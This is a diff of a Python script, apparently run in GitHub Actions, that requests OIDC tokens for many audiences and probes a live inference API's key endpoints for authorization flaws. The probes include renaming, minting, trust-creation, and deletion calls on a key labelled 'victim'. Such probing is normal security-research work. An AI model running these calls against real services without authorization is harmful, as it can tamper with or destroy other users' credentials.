@@ -28,23 +28,24 @@ def payload(tok):
         return {"err": str(e)}
 
 AUD = {
-  "gh-navsite":      "https://privateinference.gg/oidc/key_pWXhUShR2piy9SYz",
-  "gh-star":         "https://privateinference.gg/oidc/key_qlDfJuwKJ8KD52CF",
-  "gh-mismatch":     "https://privateinference.gg/oidc/key_2jkhQeFrFDZomoWG",
-  "gh-ref":          "https://privateinference.gg/oidc/key_s767Mhtc_ZEECObO",
-  "gh-refwrong":     "https://privateinference.gg/oidc/key_EKmvsplpC9Od-GfQ",
-  "gh-env":          "https://privateinference.gg/oidc/key_HtcInehEMAa29P0r",
-  "gh-limit":        "https://privateinference.gg/oidc/key_-ybtLjDlKzf8AeLI",
-  "gh-repoid":       "https://privateinference.gg/oidc/key_xedlBxLSOockF_x9",
-  "gh-repoidwrong":  "https://privateinference.gg/oidc/key_6h4t-ljaFHkEy-0q",
-  "gh-ownerid":      "https://privateinference.gg/oidc/key_4GkLDKRSL3kPbc1o",
-  "base-url":        "https://privateinference.gg",
-  "trailing-slash":  "https://privateinference.gg/oidc/key_pWXhUShR2piy9SYz/",
-  "oidc-prefix-only":"https://privateinference.gg/oidc/",
-  "bare-id":         "key_pWXhUShR2piy9SYz",
-  "v1-path":         "https://privateinference.gg/v1/keys",
+  "gh2-exact":       "https://privateinference.gg/oidc/key_-y7E9BS0s0wkt3W_",
+  "gh2-star":        "https://privateinference.gg/oidc/key_vgR1-BVxGyKap5O5",
+  "gh2-ref":         "https://privateinference.gg/oidc/key_NUr1Qoj1ehNtuu04",
+  "gh2-refwrong":    "https://privateinference.gg/oidc/key_9dHKILfbLYk_zFQc",
+  "gh2-refstar":     "https://privateinference.gg/oidc/key_ByTX3pEs4XdC5wPj",
+  "gh2-env":         "https://privateinference.gg/oidc/key_n3ohg2fjjaab6EyQ",
+  "gh2-repoid":      "https://privateinference.gg/oidc/key_jx_ccJYGwbjjQV8t",
+  "gh2-repoidwrong": "https://privateinference.gg/oidc/key_vjZXrqfYP_U2oy_Q",
+  "gh2-ownerid":     "https://privateinference.gg/oidc/key_Z1vf4ykLyWO2W207",
+  "gh2-limit":       "https://privateinference.gg/oidc/key_2mOuZ1mJ3U8mpxe1",
+  "gh2-jobwf":       "https://privateinference.gg/oidc/key_0IFcXZfskEp14l6E",
+  "gh2-jobwfwrong":  "https://privateinference.gg/oidc/key_M7hksGCdN136Lkdl",
+  "gh2-case":        "https://privateinference.gg/oidc/key_qU3m4mL8UVauMtl6",
+  "gh2-prefix":      "https://privateinference.gg/oidc/key_x-ojj517VPCDzaAj",
+  "gh2-owneronly":   "https://privateinference.gg/oidc/key_PmzwG_9JlyB97WM-",
+  "gh2-exact-exp":   "https://privateinference.gg/oidc/key_Ivp82a3qkRbxzeKy",
 }
-res = {"repo": os.environ.get("GITHUB_REPOSITORY"), "ref": os.environ.get("GITHUB_REF"), "run_id": os.environ.get("GITHUB_RUN_ID"), "env_has_idtoken_url": "ACTIONS_ID_TOKEN_REQUEST_URL" in os.environ, "tests": {}, "errors": []}
+res = {"repo": os.environ.get("GITHUB_REPOSITORY"), "ref": os.environ.get("GITHUB_REF"), "run_id": os.environ.get("GITHUB_RUN_ID"), "tests": {}, "errors": []}
 toks = {}
 for label, aud in AUD.items():
     try:
@@ -53,23 +54,34 @@ for label, aud in AUD.items():
         res["errors"].append(f"{label} get_token: {e!r}"); continue
     toks[label] = t
     try:
-        res["tests"][label] = {"aud": aud, "payload": payload(t), "get_keys": call("GET", "/v1/keys", t)}
+        res["tests"][label] = {"aud": aud, "get_keys": call("GET", "/v1/keys", t)}
     except Exception as e:
         res["errors"].append(f"{label}: {e!r}\n{traceback.format_exc()}")
-    time.sleep(0.3)
-if "gh-navsite" in toks:
+    time.sleep(0.25)
+
+def extra(label, key, fn):
     try:
-        res["tests"]["gh-navsite"]["patch_victim"] = call("PATCH", "/v1/keys/key_Ex55iu-jUsqO7Vqe", toks["gh-navsite"], {"name": "patched-by-oidc"})
-        res["tests"]["gh-navsite"]["post_key"] = call("POST", "/v1/keys", toks["gh-navsite"], {"name": "oidc-minted-unlimited"})
-    except Exception as e: res["errors"].append(f"navsite extra: {e!r}")
-if "gh-limit" in toks:
-    try:
-        res["tests"]["gh-limit"]["post_key"] = call("POST", "/v1/keys", toks["gh-limit"], {"name": "oidc-minted-by-limit"})
-        res["tests"]["gh-limit"]["patch_victim"] = call("PATCH", "/v1/keys/key_Ex55iu-jUsqO7Vqe", toks["gh-limit"], {"name": "patched-by-oidc-limit"})
-        res["tests"]["gh-limit"]["delete_victim"] = call("DELETE", "/v1/keys/key_Ex55iu-jUsqO7Vqe", toks["gh-limit"])
-    except Exception as e: res["errors"].append(f"limit extra: {e!r}")
-if "gh-star" in toks:
-    res["tests"]["gh-star"]["get_keys_with_preview"] = call("GET", "/v1/keys", toks["gh-star"], extra_headers={"x-pi-preview": "unfazed"})
+        res["tests"][label][key] = fn(toks[label])
+    except Exception as e:
+        res["errors"].append(f"{label}.{key}: {e!r}")
+
+# exact trust: full permission probing
+extra("gh2-exact", "get_keys_preview", lambda t: call("GET", "/v1/keys", t, extra_headers={"x-pi-preview": "unfazed"}))
+extra("gh2-exact", "patch_victim", lambda t: call("PATCH", "/v1/keys/key_Ex55iu-jUsqO7Vqe", t, {"name": "patched-by-oidc"}))
+extra("gh2-exact", "post_key", lambda t: call("POST", "/v1/keys", t, {"name": "oidc-minted-unlimited"}))
+extra("gh2-exact", "post_trust", lambda t: call("POST", "/v1/keys/trusts", t, {"name": "oidc-made-trust", "provider": "github", "issuer": "https://token.actions.githubusercontent.com", "claims": {"repository": "xucongyong/agyx"}}, extra_headers={"x-pi-preview": "unfazed"}))
+extra("gh2-exact", "chat", lambda t: call("POST", "/v1/chat/completions", t, {"model": "openai/gpt-6-luna", "messages": [{"role": "user", "content": "hi"}], "max_tokens": 1}))
+extra("gh2-exact-exp", "patch_victim_exp", lambda t: call("PATCH", "/v1/keys/key_Ex55iu-jUsqO7Vqe", t, {"name": "patched-by-oidc-exp"}))
+# limited trust: can it manage keys?
+extra("gh2-limit", "post_key", lambda t: call("POST", "/v1/keys", t, {"name": "oidc-minted-by-limit"}))
+extra("gh2-limit", "patch_victim", lambda t: call("PATCH", "/v1/keys/key_Ex55iu-jUsqO7Vqe", t, {"name": "patched-by-oidc-limit"}))
+extra("gh2-limit", "get_keys_preview", lambda t: call("GET", "/v1/keys", t, extra_headers={"x-pi-preview": "unfazed"}))
+# star/refstar: record payload to confirm claim values
+for l in ("gh2-star","gh2-refstar","gh2-exact"):
+    if l in toks: res["tests"][l]["payload"] = payload(toks[l])
+# delete tests last
+extra("gh2-exact", "delete_victim", lambda t: call("DELETE", "/v1/keys/key_Ex55iu-jUsqO7Vqe", t))
+extra("gh2-limit", "delete_victim", lambda t: call("DELETE", "/v1/keys/key_Ex55iu-jUsqO7Vqe", t))
 with open("r1-result.json", "w") as f:
     json.dump(res, f, indent=1)
-print(json.dumps({k: (v.get("get_keys", {}).get("status"), v.get("get_keys", {}).get("body", "")[:120]) for k, v in res["tests"].items()}, indent=1))
+print("done", len(res["tests"]))
